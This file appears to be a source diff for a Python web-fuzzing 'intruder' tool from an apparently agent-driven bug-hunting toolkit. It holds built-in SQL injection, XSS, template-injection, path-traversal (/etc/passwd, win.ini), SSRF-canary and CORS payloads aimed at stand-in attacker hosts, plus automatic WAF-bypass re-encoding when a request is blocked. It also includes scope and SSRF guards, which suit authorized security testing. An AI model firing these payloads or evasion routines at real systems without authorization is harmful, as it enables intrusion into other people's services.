@@ -1,0 +1,633 @@
+#!/usr/bin/env python3
+# skills/web-hunter/scripts/intruder_engine.py
+# Multi-mode Intruder Engine (Sniper, Battering Ram, Pitchfork, Cluster Bomb)
+# with Burp Proxy routing, bounded SSE reading, grep extraction, and differential clustering.
+
+import argparse
+import base64
+import difflib
+import hashlib
+import ipaddress
+import itertools
+import json
+import os
+import re
+import socket
+import threading
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+from concurrent.futures import ThreadPoolExecutor, as_completed
+
+MARKER_RE = re.compile(r"§(.*?)§", re.DOTALL)
+
+BUILTIN_PAYLOAD_SETS = {
+    "sqli_probe": [
+        "'", "\"", "''", "' OR '1'='1", "' OR 1=1--", "\" OR 1=1--",
+        "') OR ('1'='1", "1' AND '1'='2", "1 AND 1=1", "1 AND 1=2",
+        "';--", "${1}", "\\", "%27",
+    ],
+    "xss_probe": [
+        "<artex_xss>", "\"><artex_xss>", "'><artex_xss>",
+        "\" onfocus=alert(1) autofocus=\"", "<img src=x onerror=alert(1)>",
+        "javascript:alert(1)", "${7*7}<svg/onload=alert(1)>",
+    ],
+    "ssti_probe": [
+        "{{7*7}}", "${7*7}", "<%= 7*7 %>", "#{7*7}", "*{7*7}",
+        "{{7*'7'}}", "${{7*7}}", "{{self.__dict__}}",
+    ],
+    "path_traversal": [
+        "../", "..\\", "....//", "..%2f", "%2e%2e%2f", "%252e%252e%252f",
+        "..;/etc/passwd", "../../../../etc/passwd", "..\\..\\..\\..\\windows\\win.ini",
+        "/etc/passwd", "C:\\Windows\\win.ini",
+    ],
+    "header_smuggle_cache": [
+        "evil-artex-canary.example",
+        "127.0.0.1",
+        "localhost",
+        "evil-artex-canary.example:80",
+    ],
+    "auth_verbs": [
+        "GET", "POST", "PUT", "PATCH", "DELETE", "HEAD", "OPTIONS", "TRACE",
+    ],
+    "idor_integers": [
+        "0", "1", "2", "3", "-1", "9999", "999999", "null", "true",
+    ],
+    "graphql_probes": [
+        "{\"query\":\"{__schema{types{name}}}\"}",
+        "{\"query\":\"{__typename}\"}",
+        "{\"query\":\"query{__schema{queryType{name}mutationType{name}}}\"}",
+    ],
+}
+
+
+def build_cors_payloads(target_host: str) -> list[str]:
+    host = (target_host or "example.com").split(":")[0]
+    parts = host.split(".")
+    base = ".".join(parts[-2:]) if len(parts) >= 2 else host
+    return [
+        "https://evil-artex.example",
+        "null",
+        f"https://{host}.evil-artex.example",
+        f"https://evil{host}",
+        f"https://evil{base}",
+        f"http://{host}",
+        f"https://sub.{host}",
+    ]
+
+
+def resolve_payload_list(spec, target_host: str = "", oob_domain: str = "", baselines: list[str] | None = None) -> list[str]:
+    """Resolve a builtin preset name, dynamic macro, or explicit string list into payloads."""
+    if isinstance(spec, list):
+        raw_items = [str(x) for x in spec]
+    elif isinstance(spec, str):
+        key = spec.strip()
+        if key == "cors_origins":
+            raw_items = build_cors_payloads(target_host)
+        elif key == "ssrf_canaries":
+            oob = oob_domain or "oast-canary.example"
+            raw_items = [
+                f"http://{oob}/artex-ssrf",
+                f"https://{oob}/artex-ssrf",
+                f"http://example.com@{oob}/",
+                f"http://{target_host or 'example.com'}.{oob}/",
+            ]
+        elif key == "idor_adjacent" and baselines:
+            derived = []
+            for b in baselines:
+                if b.lstrip("-").isdigit():
+                    num = int(b)
+                    for delta in (-2, -1, 1, 2, 10):
+                        derived.append(str(num + delta))
+            raw_items = list(dict.fromkeys(derived + BUILTIN_PAYLOAD_SETS["idor_integers"]))
+        elif key in BUILTIN_PAYLOAD_SETS:
+            raw_items = list(BUILTIN_PAYLOAD_SETS[key])
+        else:
+            raw_items = [key] if key else []
+    else:
+        raw_items = []
+
+    out = []
+    for item in raw_items:
+        if oob_domain:
+            item = item.replace("{oob}", oob_domain)
+        out.append(item)
+    return out
+
+
+def apply_payload_transform(value: str, transform: str | None) -> str:
+    if not transform or transform == "none":
+        return value
+    t = transform.strip().lower()
+    if t == "url_encode":
+        return urllib.parse.quote(value, safe="")
+    if t == "double_url_encode":
+        return urllib.parse.quote(urllib.parse.quote(value, safe=""), safe="")
+    if t == "unicode_fullwidth":
+        return "".join(chr(ord(c) + 0xFEE0) if 0x21 <= ord(c) <= 0x7E else c for c in value)
+    if t == "html_entity":
+        return "".join(f"&#x{ord(c):x};" for c in value)
+    if t == "utf16":
+        return "".join(f"\\u{ord(c):04x}" for c in value)
+    if t == "chunked_comment":
+        return value.replace(" ", "/**/")
+    if t == "base64":
+        return base64.b64encode(value.encode("utf-8")).decode("ascii")
+    if t == "base64url":
+        return base64.urlsafe_b64encode(value.encode("utf-8")).decode("ascii").rstrip("=")
+    if t == "hex":
+        return value.encode("utf-8").hex()
+    return value
+
+
+def extract_positions(template: str) -> tuple[list[str], list[str], list[tuple[int, int]]]:
+    """Return (static_parts, baseline_values, spans) for §baseline§ markers."""
+    spans = []
+    baselines = []
+    parts = []
+    last_idx = 0
+    for m in MARKER_RE.finditer(template):
+        parts.append(template[last_idx:m.start()])
+        baselines.append(m.group(1))
+        spans.append((m.start(), m.end()))
+        last_idx = m.end()
+    parts.append(template[last_idx:])
+    return parts, baselines, spans
+
+
+def render_template(parts: list[str], values: list[str]) -> str:
+    out = []
+    for idx, val in enumerate(values):
+        out.append(parts[idx])
+        out.append(val)
+    out.append(parts[-1])
+    return "".join(out)
+
+
+def generate_attack_vectors(
+    template: str,
+    mode: str,
+    payload_sets: list,
+    target_host: str = "",
+    oob_domain: str = "",
+    transform: str = "none",
+    max_requests: int = 60,
+) -> tuple[list[str], list[dict]]:
+    """Generate attack tuples across Sniper, BatteringRam, Pitchfork, or ClusterBomb."""
+    parts, baselines, _ = extract_positions(template)
+    num_pos = len(baselines)
+    if num_pos == 0:
+        raise ValueError("No §payload§ markers found in raw_request template.")
+
+    resolved_sets = [
+        [apply_payload_transform(p, transform) for p in resolve_payload_list(ps, target_host, oob_domain, baselines)]
+        for ps in (payload_sets or [])
+    ]
+    if not resolved_sets or not resolved_sets[0]:
+        raise ValueError("At least one non-empty payload set is required.")
+
+    mode_norm = (mode or "sniper").strip().lower().replace("-", "_").replace(" ", "_")
+    vectors = []
+
+    if mode_norm == "sniper":
+        flat_payloads = [p for s in resolved_sets for p in s]
+        for pos_idx in range(num_pos):
+            for p in flat_payloads:
+                vals = list(baselines)
+                vals[pos_idx] = p
+                vectors.append({
+                    "position_index": pos_idx,
+                    "baseline_value": baselines[pos_idx],
+                    "payloads": {str(pos_idx): p},
+                    "rendered": render_template(parts, vals),
+                })
+                if len(vectors) >= max_requests:
+                    return baselines, vectors
+    elif mode_norm in ("battering_ram", "batteringram"):
+        for p in resolved_sets[0]:
+            vals = [p] * num_pos
+            vectors.append({
+                "position_index": "all",
+                "baseline_value": baselines,
+                "payloads": {str(i): p for i in range(num_pos)},
+                "rendered": render_template(parts, vals),
+            })
+            if len(vectors) >= max_requests:
+                return baselines, vectors
+    elif mode_norm == "pitchfork":
+        effective = [resolved_sets[i] if i < len(resolved_sets) else resolved_sets[-1] for i in range(num_pos)]
+        for combo in zip(*effective):
+            vals = list(combo)
+            vectors.append({
+                "position_index": "zip",
+                "baseline_value": baselines,
+                "payloads": {str(i): v for i, v in enumerate(vals)},
+                "rendered": render_template(parts, vals),
+            })
+            if len(vectors) >= max_requests:
+                return baselines, vectors
+    elif mode_norm in ("cluster_bomb", "clusterbomb"):
+        effective = [resolved_sets[i] if i < len(resolved_sets) else resolved_sets[-1] for i in range(num_pos)]
+        for combo in itertools.product(*effective):
+            vals = list(combo)
+            vectors.append({
+                "position_index": "cartesian",
+                "baseline_value": baselines,
+                "payloads": {str(i): v for i, v in enumerate(vals)},
+                "rendered": render_template(parts, vals),
+            })
+            if len(vectors) >= max_requests:
+                return baselines, vectors
+    else:
+        raise ValueError(f"Unsupported attack_mode '{mode}'. Use sniper, battering_ram, pitchfork, or cluster_bomb.")
+
+    return baselines, vectors
+
+
+def _parse_raw_http_for_dispatch(raw_request: str, target_host: str, target_port: int, use_https: bool):
+    normalized = raw_request.replace("\r\n", "\n")
+    head, sep, body = normalized.partition("\n\n")
+    lines = head.split("\n")
+    if not lines or not lines[0].strip():
+        raise ValueError("Malformed HTTP request line")
+    first_parts = lines[0].strip().split()
+    method = first_parts[0].upper()
+    path = first_parts[1] if len(first_parts) >= 2 else "/"
+    headers = {}
+    for line in lines[1:]:
+        if ":" in line:
+            k, v = line.split(":", 1)
+            k_clean = k.strip()
+            if k_clean.lower() == "content-length":
+                continue
+            headers[k_clean] = v.strip()
+    scheme = "https" if use_https else "http"
+    default_port = 443 if use_https else 80
+    if int(target_port) == default_port:
+        url = f"{scheme}://{target_host}{path}"
+    else:
+        url = f"{scheme}://{target_host}:{target_port}{path}"
+    return url, method, headers, body
+
+
+def _read_bounded_body(resp, sse_wait_sec: float = 1.5, max_bytes: int = 65536) -> tuple[str, dict, str]:
+    hdrs = dict(getattr(resp, "headers", {}) or {})
+    ct = ""
+    for k, v in hdrs.items():
+        if str(k).lower() == "content-type":
+            ct = str(v).lower()
+            break
+    if "text/event-stream" in ct:
+        deadline = time.monotonic() + max(0.2, min(sse_wait_sec, 5.0))
+        chunks = []
+        total = 0
+        sock = getattr(getattr(getattr(resp, "fp", None), "raw", None), "_sock", None)
+        if sock is not None and hasattr(sock, "settimeout"):
+            try:
+                sock.settimeout(0.2)
+            except Exception:
+                pass
+        while time.monotonic() < deadline and total < max_bytes:
+            try:
+                line = resp.readline(min(8192, max_bytes - total))
+            except Exception:
+                break
+            if not line:
+                break
+            chunks.append(line)
+            total += len(line)
+            if line in (b"\n", b"\r\n") and total > 0:
+                deadline = min(deadline, time.monotonic() + 0.1)
+        return b"".join(chunks).decode("utf-8", errors="replace"), hdrs, "sse_bounded"
+    data = resp.read(max_bytes)
+    return data.decode("utf-8", errors="replace"), hdrs, "buffered"
+
+
+class _NoRedirectHandler(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+import os, sys as _sys
+
+_COMMON_DIR = os.path.abspath(os.path.join(os.path.dirname(__file__), "..", "..", "_common"))
+if _COMMON_DIR not in _sys.path:
+    _sys.path.insert(0, _COMMON_DIR)
+from artex_guard import (
+    allow_internal_targets as _guard_allow_internal,
+    check_ssrf_url as _shared_check_ssrf_url,
+    enforce_program_profile as _enforce_program_profile,
+)
+
+
+def _check_ssrf_url(url: str, allow_private_lab: bool = False, strict_dns: bool = False):
+    if strict_dns:
+        os.environ["ARTEX_STRICT_DNS"] = "1"
+    eff_internal = bool(allow_private_lab or _guard_allow_internal())
+    _enforce_program_profile(url, method="GET", allow_internal=eff_internal)
+    _shared_check_ssrf_url(url, allow_internal=eff_internal)
+
+
+class _ScopedRedirectHandler(urllib.request.HTTPRedirectHandler):
+    def __init__(self, allow_private_lab: bool = False, strict_dns: bool = False):
+        self.allow_private_lab = allow_private_lab
+        self.strict_dns = strict_dns
+
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        _check_ssrf_url(newurl, allow_private_lab=self.allow_private_lab, strict_dns=self.strict_dns)
+        return super().redirect_request(req, fp, code, msg, headers, newurl)
+
+
+def _send_single_probe(
+    raw_request: str,
+    target_host: str,
+    target_port: int,
+    use_https: bool,
+    proxy_url: str = "",
+    follow_redirects: bool = False,
+    timeout: float = 10.0,
+    allow_private_lab: bool = False,
+    strict_dns: bool = False,
+) -> dict:
+    url, method, headers, body = _parse_raw_http_for_dispatch(raw_request, target_host, target_port, use_https)
+    _check_ssrf_url(url, allow_private_lab=allow_private_lab, strict_dns=strict_dns)
+    body_bytes = body.encode("utf-8") if body else None
+
+    handlers = []
+    if proxy_url:
+        parsed_proxy = urllib.parse.urlparse(proxy_url)
+        phost = parsed_proxy.hostname or "127.0.0.1"
+        pport = parsed_proxy.port or 8080
+        handlers.append(urllib.request.ProxyHandler({"http": f"http://{phost}:{pport}", "https": f"http://{phost}:{pport}"}))
+    if not follow_redirects:
+        handlers.append(_NoRedirectHandler())
+    else:
+        handlers.append(_ScopedRedirectHandler(allow_private_lab=allow_private_lab, strict_dns=strict_dns))
+    opener = urllib.request.build_opener(*handlers)
+    req = urllib.request.Request(url, data=body_bytes, headers=headers, method=method)
+
+    start = time.monotonic()
+    proxied = bool(proxy_url)
+    try:
+        with opener.open(req, timeout=timeout) as resp:
+            elapsed_ms = round((time.monotonic() - start) * 1000, 2)
+            resp_body, resp_hdrs, stream_mode = _read_bounded_body(resp)
+            return {
+                "status_code": resp.status,
+                "headers": resp_hdrs,
+                "body": resp_body,
+                "length": len(resp_body.encode("utf-8", errors="replace")),
+                "elapsed_ms": elapsed_ms,
+                "stream_mode": stream_mode,
+                "proxied": proxied,
+                "error": "",
+            }
+    except urllib.error.HTTPError as e:
+        elapsed_ms = round((time.monotonic() - start) * 1000, 2)
+        resp_body, resp_hdrs, stream_mode = _read_bounded_body(e)
+        return {
+            "status_code": e.code,
+            "headers": resp_hdrs,
+            "body": resp_body,
+            "length": len(resp_body.encode("utf-8", errors="replace")),
+            "elapsed_ms": elapsed_ms,
+            "stream_mode": stream_mode,
+            "proxied": proxied,
+            "error": "",
+        }
+    except Exception as e:
+        if proxy_url:
+            # Retry direct if proxy is unreachable while preserving allow_private_lab & strict_dns
+            return _send_single_probe(
+                raw_request, target_host, target_port, use_https,
+                proxy_url="", follow_redirects=follow_redirects, timeout=timeout,
+                allow_private_lab=allow_private_lab, strict_dns=strict_dns,
+            ) | {"proxy_fallback_error": str(e)}
+        return {
+            "status_code": 0,
+            "headers": {},
+            "body": "",
+            "length": 0,
+            "elapsed_ms": round((time.monotonic() - start) * 1000, 2),
+            "stream_mode": "error",
+            "proxied": False,
+            "error": str(e),
+        }
+
+
+def _default_proxy_url() -> str:
+    env_p = os.environ.get("BURP_PROXY_URL", "").strip()
+    if env_p:
+        return env_p
+    host = os.environ.get("BURP_HOST", "").strip()
+    if host:
+        return f"http://{host}:8080"
+    return ""
+
+
+def run_intruder_attack(config: dict) -> dict:
+    raw_request = config.get("raw_request", "")
+    target_host = config.get("target_host", "").strip()
+    use_https = bool(config.get("use_https", False))
+    target_port = int(config.get("target_port") or (443 if use_https else 80))
+    mode = config.get("attack_mode", "sniper")
+    payload_sets = config.get("payload_sets", [])
+    oob_domain = str(config.get("oob_domain", "") or "")
+    transform = str(config.get("transform", "none") or "none")
+    max_requests = max(1, min(int(config.get("max_requests") or 60), 250))
+    workers = max(1, min(int(config.get("workers") or 4), 12))
+    delay_ms = max(0, min(int(config.get("delay_ms") or 0), 5000))
+    follow_redirects = bool(config.get("follow_redirects", False))
+    allow_lab = bool(config.get("allow_private_lab", False))
+    strict_dns = bool(config.get("strict_dns", False))
+    grep_patterns = [re.compile(p, re.IGNORECASE) for p in (config.get("grep_regex") or []) if p]
+    proxy_url = config.get("proxy_url")
+    if proxy_url is None:
+        proxy_url = _default_proxy_url()
+
+    if not raw_request or not target_host:
+        return {"error": "raw_request and target_host are required."}
+
+    parts, baselines, _ = extract_positions(raw_request)
+    baseline_raw = render_template(parts, baselines)
+    baselines_out, vectors = generate_attack_vectors(
+        raw_request, mode, payload_sets, target_host=target_host,
+        oob_domain=oob_domain, transform=transform, max_requests=max_requests,
+    )
+
+    baseline_resp = _send_single_probe(
+        baseline_raw, target_host, target_port, use_https,
+        proxy_url=proxy_url, follow_redirects=follow_redirects,
+        allow_private_lab=allow_lab, strict_dns=strict_dns,
+    )
+    base_hash = hashlib.sha256(baseline_resp["body"].encode("utf-8", errors="replace")).hexdigest()[:16]
+    base_lines = baseline_resp["body"].splitlines()
+    base_status = baseline_resp["status_code"]
+    base_len = baseline_resp["length"]
+    base_ms = baseline_resp["elapsed_ms"]
+
+    rate_lock = threading.Lock()
+    last_send = [0.0]
+    dynamic_delay_ms = [float(delay_ms)]
+    adapted_bypasses = []
+    adapt_lock = threading.Lock()
+
+    def _exec(idx: int, vec: dict) -> dict:
+        with rate_lock:
+            cur_delay = dynamic_delay_ms[0]
+            if cur_delay > 0:
+                wait = (cur_delay / 1000.0) - (time.monotonic() - last_send[0])
+                if wait > 0:
+                    time.sleep(wait)
+                last_send[0] = time.monotonic()
+
+        resp = _send_single_probe(
+            vec["rendered"], target_host, target_port, use_https,
+            proxy_url=proxy_url, follow_redirects=follow_redirects,
+            allow_private_lab=allow_lab, strict_dns=strict_dns,
+        )
+        # Live mid-run adaptive reaction: AIMD pacing on 429 & encoding rotation on 403/406 WAF blocks
+        if resp["status_code"] == 429:
+            with rate_lock:
+                dynamic_delay_ms[0] = min(5000.0, max(250.0, dynamic_delay_ms[0] * 1.5 + 150.0))
+            time.sleep(min(2.0, dynamic_delay_ms[0] / 1000.0))
+        elif resp["status_code"] in (403, 406) and base_status not in (403, 406):
+            for alt_tx in ("double_url_encode", "chunked_comment", "unicode_fullwidth"):
+                alt_vals = [baselines[i] for i in range(len(baselines))]
+                for k_idx, orig_v in vec["payloads"].items():
+                    if k_idx.isdigit():
+                        alt_vals[int(k_idx)] = apply_payload_transform(orig_v, alt_tx)
+                alt_rendered = render_template(parts, alt_vals)
+                alt_resp = _send_single_probe(
+                    alt_rendered, target_host, target_port, use_https,
+                    proxy_url=proxy_url, follow_redirects=follow_redirects,
+                    allow_private_lab=allow_lab, strict_dns=strict_dns,
+                )
+                if alt_resp["status_code"] not in (0, 403, 406):
+                    resp = alt_resp
+                    with adapt_lock:
+                        if len(adapted_bypasses) < 20:
+                            adapted_bypasses.append({"index": idx, "transform": alt_tx, "status_code": alt_resp["status_code"]})
+                    break
+        body = resp["body"]
+        resp_hash = hashlib.sha256(body.encode("utf-8", errors="replace")).hexdigest()[:16]
+        sim = round(difflib.SequenceMatcher(None, base_lines[:150], body.splitlines()[:150]).quick_ratio(), 3)
+
+        grep_hits = []
+        for pat in grep_patterns:
+            m = pat.search(body)
+            if m:
+                grep_hits.append(m.group(0)[:120])
+
+        reflected = []
+        for val in vec["payloads"].values():
+            if len(val) >= 3 and val in body:
+                reflected.append(val)
+
+        interesting_reasons = []
+        if resp["status_code"] != base_status and resp["status_code"] != 0:
+            interesting_reasons.append(f"status_changed:{base_status}->{resp['status_code']}")
+        if abs(resp["length"] - base_len) > max(32, int(base_len * 0.15)):
+            interesting_reasons.append(f"length_delta:{resp['length'] - base_len:+d}")
+        if sim < 0.88 and resp["status_code"] != 0:
+            interesting_reasons.append(f"similarity_drop:{sim}")
+        if resp["elapsed_ms"] > max(2000.0, base_ms * 3.0 + 1000.0):
+            interesting_reasons.append(f"timing_outlier:{resp['elapsed_ms']}ms")
+        if reflected:
+            interesting_reasons.append("payload_reflected")
+        if grep_hits:
+            interesting_reasons.append("grep_match")
+
+        # Highlight interesting CORS headers when fuzzing Origin
+        acao = ""
+        acac = ""
+        for hk, hv in resp["headers"].items():
+            if hk.lower() == "access-control-allow-origin":
+                acao = hv
+            elif hk.lower() == "access-control-allow-credentials":
+                acac = hv
+        if acao:
+            interesting_reasons.append(f"acao:{acao}" + (f"+acac:{acac}" if acac else ""))
+
+        return {
+            "index": idx,
+            "position_index": vec["position_index"],
+            "payloads": vec["payloads"],
+            "status_code": resp["status_code"],
+            "length": resp["length"],
+            "elapsed_ms": resp["elapsed_ms"],
+            "body_hash": resp_hash,
+            "similarity_to_baseline": sim,
+            "reflected": reflected,
+            "grep_hits": grep_hits,
+            "interesting": bool(interesting_reasons),
+            "reasons": interesting_reasons,
+            "body_snippet": body[:400] if interesting_reasons else "",
+            "error": resp.get("error", ""),
+        }
+
+    results = []
+    with ThreadPoolExecutor(max_workers=workers) as pool:
+        futs = {pool.submit(_exec, idx, vec): idx for idx, vec in enumerate(vectors)}
+        for fut in as_completed(futs):
+            results.append(fut.result())
+
+    results.sort(key=lambda r: (0 if r["interesting"] else 1, r["index"]))
+
+    clusters = {}
+    for r in results:
+        sig = f"{r['status_code']}:{r['body_hash']}"
+        c = clusters.setdefault(sig, {"signature": sig, "status_code": r["status_code"], "count": 0, "sample_length": r["length"]})
+        c["count"] += 1
+
+    interesting_results = [r for r in results if r["interesting"]]
+    return {
+        "status": "completed",
+        "attack_mode": mode,
+        "target": f"{'https' if use_https else 'http'}://{target_host}:{target_port}",
+        "positions_count": len(baselines_out),
+        "baseline_values": baselines_out,
+        "adapted_bypasses": adapted_bypasses,
+        "baseline": {
+            "status_code": base_status,
+            "length": base_len,
+            "elapsed_ms": base_ms,
+            "body_hash": base_hash,
+            "stream_mode": baseline_resp["stream_mode"],
+        },
+        "total_requests_sent": len(results),
+        "interesting_count": len(interesting_results),
+        "response_clusters": sorted(clusters.values(), key=lambda x: -x["count"]),
+        "interesting_results": interesting_results[:30],
+        "all_results_summary": [
+            {k: r[k] for k in ("index", "payloads", "status_code", "length", "elapsed_ms", "similarity_to_baseline", "interesting", "reasons")}
+            for r in results[:60]
+        ],
+    }
+
+
+def main():
+    parser = argparse.ArgumentParser(description="ARTEX Multi-Mode Intruder Engine")
+    parser.add_argument("--config-json", help="JSON config string or path")
+    parser.add_argument("--out-json", help="Optional output file path")
+    args = parser.parse_args()
+
+    if args.config_json and os.path.exists(args.config_json):
+        with open(args.config_json, "r", encoding="utf-8") as f:
+            cfg = json.load(f)
+    elif args.config_json:
+        cfg = json.loads(args.config_json)
+    else:
+        cfg = json.load(open(0, encoding="utf-8"))
+
+    report = run_intruder_attack(cfg)
+    if args.out_json:
+        os.makedirs(os.path.dirname(os.path.abspath(args.out_json)), exist_ok=True)
+        with open(args.out_json, "w", encoding="utf-8") as f:
+            json.dump(report, f, indent=2)
+    print(json.dumps(report, indent=2))
+
+
+if __name__ == "__main__":
+    main()
